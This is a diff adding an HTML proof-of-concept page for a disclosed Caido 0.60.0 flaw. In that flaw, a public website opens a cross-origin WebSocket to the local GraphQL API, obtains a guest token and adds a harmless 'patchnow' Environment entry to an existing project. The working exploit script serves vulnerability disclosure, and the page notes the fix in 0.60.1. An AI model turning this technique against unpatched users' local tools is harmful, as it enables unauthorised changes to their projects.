@@ -1,0 +1,196 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Caido 0.60.0 cross-origin WebSocket PoC</title>
+  <style>
+    :root { font-family: ui-sans-serif, system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif; color: #e8ecf5; background: #10131b; }
+    body { margin: 0; padding: 48px 20px; }
+    main { max-width: 720px; margin: auto; }
+    .eyebrow { color: #87a8ff; font-size: 13px; font-weight: 700; letter-spacing: .11em; text-transform: uppercase; }
+    h1 { font-size: clamp(30px, 5vw, 44px); line-height: 1.12; margin: 12px 0 16px; }
+    p { color: #b8c0d3; line-height: 1.6; }
+    .card { background: #191f2c; border: 1px solid #343d50; border-radius: 16px; padding: 24px; margin-top: 24px; }
+    .route { display: flex; flex-wrap: wrap; align-items: center; gap: 8px; color: #d7e2ff; font-size: 14px; }
+    code { background: #252e40; border-radius: 5px; padding: 2px 6px; overflow-wrap: anywhere; }
+    .arrow { color: #87a8ff; }
+    button { appearance: none; background: #7397ff; color: #10131b; border: 0; border-radius: 10px; padding: 13px 18px; font: inherit; font-weight: 700; cursor: pointer; margin-top: 20px; }
+    button:hover { background: #99b2ff; }
+    button:disabled { opacity: .55; cursor: not-allowed; }
+    input { background: #252e40; color: #e8ecf5; border: 1px solid #4b5871; border-radius: 8px; padding: 8px 10px; font: inherit; width: 90px; }
+    a { color: #a9bfff; }
+    #result { min-height: 24px; font-weight: 650; }
+    #log { margin: 16px 0 0; padding-left: 22px; color: #c9d1e2; line-height: 1.75; }
+    #log li.ok::marker { color: #71d3aa; }
+    #log li.error::marker { color: #ff7e89; }
+    .note { font-size: 13px; }
+    figure { margin: 24px 0; }
+    figure img { display: block; max-width: 100%; height: auto; border: 1px solid #343d50; border-radius: 10px; }
+    figcaption { margin-top: 8px; color: #b8c0d3; font-size: 13px; line-height: 1.5; }
+  </style>
+</head>
+<body>
+<main>
+  <div class="eyebrow">Caido 0.60.0 security demonstration</div>
+  <h1>A public page can change a local Caido project</h1>
+  <p>On affected setups, an unrelated website can reach Caido's local GraphQL WebSocket API. This demonstration adds an empty Environment entry to an existing project so the change is easy to verify. On the tested Linux setup, guest-token creation was available by default: the public page worked without a new profile or a guest sign-in. Caido 0.60.1 rejects the cross-origin connection. <a href="https://github.com/aringo/Caido_Security_Update">Read the findings and limits</a>.</p>
+  <div class="card">
+    <p><label for="target">Local API port</label><br><input id="target" type="number" min="1" max="65535" step="1" value="8080" inputmode="numeric"></p>
+    <div class="route"><code id="page-origin"></code><span class="arrow">→ WebSocket →</span><code id="api-target"></code></div>
+    <p id="permission" class="note">Checking browser localhost permission…</p>
+    <p>Clicking the button requests a token through Caido's guest-login API, selects an existing project, and adds an Environment entry named <strong>patchnow</strong>. If that name exists, it uses the next number. The token stays in this page's memory.</p>
+    <button id="run" type="button">Add patchnow environment</button>
+    <p id="result" aria-live="polite"></p>
+    <ol id="log" aria-live="polite"></ol>
+    <p>In Caido, select <strong>Environment</strong> to see the new entry.</p>
+  </div>
+  <p class="note">Use the API port shown in Caido's browser proxy settings. If guest login is unavailable in your setup, create a separate profile and run it as guest before testing. This page makes no change until you click. The public page server does not receive your token or project data.</p>
+  <section aria-labelledby="evidence-heading">
+    <h2 id="evidence-heading">Observed result</h2>
+    <p>In the Linux test, the public page reported that it created and read back an Environment entry. The entry also appeared in Caido.</p>
+    <figure>
+      <img src="images/poc-success.png" alt="PoC success output showing an Environment entry created and read back" loading="lazy">
+      <figcaption>The PoC result. The project name is redacted. This screenshot shows an earlier page version; its local-app link and “guest project” label have been removed from the live page.</figcaption>
+    </figure>
+    <figure>
+      <img src="images/environment-entries.png" alt="Caido Environments list showing patchnow entries" loading="lazy">
+      <figcaption>The resulting entries in Caido's Environment view.</figcaption>
+    </figure>
+  </section>
+</main>
+<script>
+  const button = document.querySelector("#run");
+  const result = document.querySelector("#result");
+  const log = document.querySelector("#log");
+  const permission = document.querySelector("#permission");
+  const target = document.querySelector("#target");
+  const apiTarget = document.querySelector("#api-target");
+  document.querySelector("#page-origin").textContent = location.origin;
+  const requestedPort = Number(new URLSearchParams(location.search).get("port"));
+  if (Number.isInteger(requestedPort) && requestedPort >= 1 && requestedPort <= 65535) target.value = String(requestedPort);
+  function refreshTarget() {
+    const port = Number(target.value);
+    const valid = Number.isInteger(port) && port >= 1 && port <= 65535;
+    apiTarget.textContent = valid ? `127.0.0.1:${port}` : "Enter a valid port";
+    button.disabled = !valid;
+  }
+  target.addEventListener("input", refreshTarget);
+  refreshTarget();
+  let nextId = 0;
+
+  async function refreshPermission() {
+    try {
+      const status = await navigator.permissions.query({ name: "loopback-network" });
+      permission.textContent = `Chrome loopback permission setting: ${status.state}. The configured proxy may still carry the connection without a prompt.`;
+      status.onchange = () => { permission.textContent = `Chrome loopback permission setting: ${status.state}. The configured proxy may still carry the connection without a prompt.`; };
+      return status.state;
+    } catch {
+      permission.textContent = "Browser localhost permission: this browser does not report its state here.";
+      return "unknown";
+    }
+  }
+  refreshPermission();
+
+  function step(message, kind = "ok") {
+    const item = document.createElement("li");
+    item.className = kind;
+    item.textContent = message;
+    log.append(item);
+  }
+
+  function connect(port, token) {
+    return new Promise((resolve, reject) => {
+      const socket = new WebSocket(`ws://127.0.0.1:${port}/ws/graphql`, "graphql-transport-ws");
+      const timeout = setTimeout(() => { socket.close(); reject(new Error("WebSocket connection timed out")); }, 5000);
+      socket.addEventListener("open", () => {
+        socket.send(JSON.stringify({ type: "connection_init", payload: token ? { Authorization: `Bearer ${token}` } : {} }));
+      });
+      socket.addEventListener("message", event => {
+        const message = JSON.parse(event.data);
+        if (message.type === "connection_ack") { clearTimeout(timeout); resolve(socket); }
+      });
+      socket.addEventListener("error", () => { clearTimeout(timeout); reject(new Error("WebSocket connection was rejected")); });
+      socket.addEventListener("close", () => { clearTimeout(timeout); });
+    });
+  }
+
+  function execute(socket, query) {
+    return new Promise((resolve, reject) => {
+      const id = String(++nextId);
+      const timeout = setTimeout(() => { socket.removeEventListener("message", onMessage); reject(new Error("GraphQL request timed out")); }, 5000);
+      function onMessage(event) {
+        const message = JSON.parse(event.data);
+        if (message.id !== id) return;
+        if (message.type === "next") {
+          clearTimeout(timeout);
+          socket.removeEventListener("message", onMessage);
+          resolve(message.payload);
+        } else if (message.type === "error") {
+          clearTimeout(timeout);
+          socket.removeEventListener("message", onMessage);
+          reject(new Error(JSON.stringify(message.payload)));
+        }
+      }
+      socket.addEventListener("message", onMessage);
+      socket.send(JSON.stringify({ id, type: "subscribe", payload: { query } }));
+    });
+  }
+
+  function dataOrThrow(response) {
+    if (response.errors?.length) throw new Error(response.errors[0].message);
+    return response.data;
+  }
+
+  button.addEventListener("click", async () => {
+    button.disabled = true;
+    target.disabled = true;
+    const port = Number(target.value);
+    if (!Number.isInteger(port) || port < 1 || port > 65535) return;
+    log.replaceChildren();
+    result.textContent = "Running…";
+    let guestSocket;
+    let authenticatedSocket;
+    try {
+      guestSocket = await connect(port);
+      step("Cross-origin WebSocket connection accepted.");
+      const login = dataOrThrow(await execute(guestSocket, "mutation { loginAsGuest { token { accessToken } error { __typename } } }"));
+      const token = login.loginAsGuest?.token?.accessToken;
+      if (!token) throw new Error(`Guest login failed: ${login.loginAsGuest?.error?.__typename ?? "unknown error"}`);
+      step("Guest token obtained (kept in memory).");
+      guestSocket.close();
+      authenticatedSocket = await connect(port, token);
+      const listed = dataOrThrow(await execute(authenticatedSocket, "query { projects { id name } }"));
+      const project = listed.projects?.[0];
+      if (!project) throw new Error("No project is available. Open a project in Caido before retrying.");
+      const selected = dataOrThrow(await execute(authenticatedSocket, `mutation { selectProject(id:${JSON.stringify(project.id)}) { currentProject { project { name } } error { __typename } } }`));
+      if (!selected.selectProject?.currentProject) throw new Error(`Project selection failed: ${selected.selectProject?.error?.__typename ?? "unknown error"}`);
+      step(`Selected existing project: ${project.name}.`);
+      const before = dataOrThrow(await execute(authenticatedSocket, "query { environments { name } }"));
+      const existing = new Set(before.environments?.map(environment => environment.name) ?? []);
+      let name = "patchnow";
+      for (let number = 2; existing.has(name); number++) name = `patchnow-${number}`;
+      const created = dataOrThrow(await execute(authenticatedSocket, `mutation { createEnvironment(input:{name:${JSON.stringify(name)},variables:[]}) { environment { name } error { __typename } } }`));
+      if (!created.createEnvironment?.environment) throw new Error(`Environment creation failed: ${created.createEnvironment?.error?.__typename ?? "unknown error"}`);
+      step(`Created environment: ${name}.`);
+      const after = dataOrThrow(await execute(authenticatedSocket, "query { environments { name } }"));
+      if (!after.environments?.some(environment => environment.name === name)) throw new Error("Environment was not found in the follow-up query");
+      step(`Read ${name} back through the WebSocket API.`);
+      result.textContent = `Confirmed: this page added ${name} to ${project.name} on port ${port}. Open Environment in Caido to see it.`;
+    } catch (error) {
+      const permissionState = await refreshPermission();
+      step(error.message, "error");
+      result.textContent = permissionState === "denied"
+        ? "The connection failed and Chrome reports localhost permission denied; no Environment entry was created."
+        : "The request failed. If the port and guest project are correct, this is the expected result after the patch.";
+    } finally {
+      refreshPermission();
+      guestSocket?.close();
+      authenticatedSocket?.close();
+      target.disabled = false;
+      refreshTarget();
+    }
+  });
+</script>
+</body>
+</html>
